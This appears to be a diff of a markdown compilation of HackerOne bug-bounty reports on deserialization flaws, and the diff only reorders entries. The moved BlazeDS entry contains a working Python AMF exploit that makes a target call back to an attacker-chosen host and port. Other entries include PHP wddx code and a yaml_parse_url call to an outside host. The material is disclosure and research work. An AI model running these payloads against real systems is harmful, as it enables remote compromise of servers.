@@ -153,33 +153,6 @@ http://git.php.net/?p=php-src.git;a=commit;h=426aeb2808955ee3d3f52e0cfb102834cdb
         </data>
 ```
 
-## #161216 wddx_deserialize null dereference — ibb — $500 — Memory Corruption - Generic
-Source: `hackerone/reports/2019/161216.md` (https://hackerone.com/reports/161216)
-
-```
-https://github.com/php/php-src/blob/master/ext/wddx/wddx.c#L896
-
-                if (!strcmp((char *)name, EL_BINARY)) {
-                        zend_string *new_str = php_base64_decode(
-                                (unsigned char *)Z_STRVAL(ent1->data), Z_STRLEN(ent1->data));
-                        zval_ptr_dtor(&ent1->data);
-                        ZVAL_STR(&ent1->data, new_str);
-                }
-```
-
-```
-http://git.php.net/?p=php-src.git;a=commit;h=698a691724c0a949295991e5df091ce16f899e02
-```
-
-```
-                if (!strcmp((char *)name, EL_BINARY)) {
-                        zend_string *new_str = php_base64_decode(
-                                (unsigned char *)Z_STRVAL(ent1->data), Z_STRLEN(ent1->data));
-                        zval_ptr_dtor(&ent1->data);
-                        ZVAL_STR(&ent1->data, new_str);
-                }
-```
-
 ## #73257 PHP yaml_parse/yaml_parse_file/yaml_parse_url Unsafe Deserialization — ibb — $500 — None
 Source: `hackerone/reports/2015/73257.md` (https://hackerone.com/reports/73257)
 
@@ -211,6 +184,33 @@ yaml_parse_url('http://autosectools.com/yaml.txt');
     function __destruct() {
        echo 'destructor invoked';
     }
+```
+
+## #161216 wddx_deserialize null dereference — ibb — $500 — Memory Corruption - Generic
+Source: `hackerone/reports/2019/161216.md` (https://hackerone.com/reports/161216)
+
+```
+https://github.com/php/php-src/blob/master/ext/wddx/wddx.c#L896
+
+                if (!strcmp((char *)name, EL_BINARY)) {
+                        zend_string *new_str = php_base64_decode(
+                                (unsigned char *)Z_STRVAL(ent1->data), Z_STRLEN(ent1->data));
+                        zval_ptr_dtor(&ent1->data);
+                        ZVAL_STR(&ent1->data, new_str);
+                }
+```
+
+```
+http://git.php.net/?p=php-src.git;a=commit;h=698a691724c0a949295991e5df091ce16f899e02
+```
+
+```
+                if (!strcmp((char *)name, EL_BINARY)) {
+                        zend_string *new_str = php_base64_decode(
+                                (unsigned char *)Z_STRVAL(ent1->data), Z_STRLEN(ent1->data));
+                        zval_ptr_dtor(&ent1->data);
+                        ZVAL_STR(&ent1->data, new_str);
+                }
 ```
 
 ## #396954 Attacker can add arbitrary data to the blockchain without paying gas — rootstocklabs — - — Deserialization of Untrusted Data
@@ -328,51 +328,6 @@ Source: `hackerone/reports/2024/2255968.md` (https://hackerone.com/reports/22559
     [e][Org2.peer0] 2023-10-14 23:07:34.079 CEST 0099 INFO [kvledger] commit -> [testchannel] Committed block [10] with 1 transaction(s) in 0ms (state_validation=0ms block_and_pvtdata_commit=0ms state_commit=0ms) commitHash=[c5ecca818da9319af2f276dd01cd1337938f20c3535dd23f95a33933a114fe84]
 ```
 
-## #728614 [HTAF4-213] [Pre-submission] Unsafe AMF deserialization (CVE-2017-5641) in Apache Flex BlazeDS at the https://www.███████/daip/messagebroker/amf — deptofdefense — - — Deserialization of Untrusted Data
-Source: `hackerone/reports/2024/728614.md` (https://hackerone.com/reports/728614)
-
-```
-POST /daip/messagebroker/amf HTTP/1.1
-Host: www.███████
-Connection: close
-Accept-Encoding: gzip, deflate
-Accept: */*
-User-Agent: python-requests/2.22.0
-Content-Type: application/x-amf
-Content-Length: 51
-
-<your collaborator host>
-```
-
-```
-import struct
-import sys
-import requests
- 
-if len(sys.argv) != 3:
-    print "Usage: host port"
-    quit()
- 
-
-callback_IP = sys.argv[1]
-callback_port = sys.argv[2]
- 
-amf_payload = '\x00\x03\x00\x00\x00\x01\x00\x00\x00\x00\xff\xff\xff\xff\x11\x0a' + \
-              '\x07\x33' + 'sun.rmi.server.UnicastRef' + struct.pack('>H', len(callback_IP)) + callback_IP + \
-              struct.pack('>I', int(callback_port)) + \
-              '\xf9\x6a\x76\x7b\x7c\xde\x68\x4f\x76\xd8\xaa\x3d\x00\x00\x01\x5b\xb0\x4c\x1d\x81\x80\x01\x00';
- 
-url = "https://www.███████/daip/messagebroker/amf"
-headers = {'Content-Type': 'application/x-amf'}
-response = requests.post(url, headers=headers, data=amf_payload, verify=False)
-```
-
-```
-              '\x07\x33' + 'sun.rmi.server.UnicastRef' + struct.pack('>H', len(callback_IP)) + callback_IP + \
-              struct.pack('>I', int(callback_port)) + \
-              '\xf9\x6a\x76\x7b\x7c\xde\x68\x4f\x76\xd8\xaa\x3d\x00\x00\x01\x5b\xb0\x4c\x1d\x81\x80\x01\x00';
-```
-
 ## #921288 Arbitrary File delete via PHAR deserialization — concretecms — - — Deserialization of Untrusted Data
 Source: `hackerone/reports/2021/921288.md` (https://hackerone.com/reports/921288)
 
@@ -456,6 +411,51 @@ Source: `hackerone/reports/2021/921288.md` (https://hackerone.com/reports/921288
 
         return $e;
     }
+```
+
+## #728614 [HTAF4-213] [Pre-submission] Unsafe AMF deserialization (CVE-2017-5641) in Apache Flex BlazeDS at the https://www.███████/daip/messagebroker/amf — deptofdefense — - — Deserialization of Untrusted Data
+Source: `hackerone/reports/2024/728614.md` (https://hackerone.com/reports/728614)
+
+```
+POST /daip/messagebroker/amf HTTP/1.1
+Host: www.███████
+Connection: close
+Accept-Encoding: gzip, deflate
+Accept: */*
+User-Agent: python-requests/2.22.0
+Content-Type: application/x-amf
+Content-Length: 51
+
+<your collaborator host>
+```
+
+```
+import struct
+import sys
+import requests
+ 
+if len(sys.argv) != 3:
+    print "Usage: host port"
+    quit()
+ 
+
+callback_IP = sys.argv[1]
+callback_port = sys.argv[2]
+ 
+amf_payload = '\x00\x03\x00\x00\x00\x01\x00\x00\x00\x00\xff\xff\xff\xff\x11\x0a' + \
+              '\x07\x33' + 'sun.rmi.server.UnicastRef' + struct.pack('>H', len(callback_IP)) + callback_IP + \
+              struct.pack('>I', int(callback_port)) + \
+              '\xf9\x6a\x76\x7b\x7c\xde\x68\x4f\x76\xd8\xaa\x3d\x00\x00\x01\x5b\xb0\x4c\x1d\x81\x80\x01\x00';
+ 
+url = "https://www.███████/daip/messagebroker/amf"
+headers = {'Content-Type': 'application/x-amf'}
+response = requests.post(url, headers=headers, data=amf_payload, verify=False)
+```
+
+```
+              '\x07\x33' + 'sun.rmi.server.UnicastRef' + struct.pack('>H', len(callback_IP)) + callback_IP + \
+              struct.pack('>I', int(callback_port)) + \
+              '\xf9\x6a\x76\x7b\x7c\xde\x68\x4f\x76\xd8\xaa\x3d\x00\x00\x01\x5b\xb0\x4c\x1d\x81\x80\x01\x00';
 ```
 
 ## #1702859 Unexpected deserialization in Kredis — rails — - — Deserialization of Untrusted Data
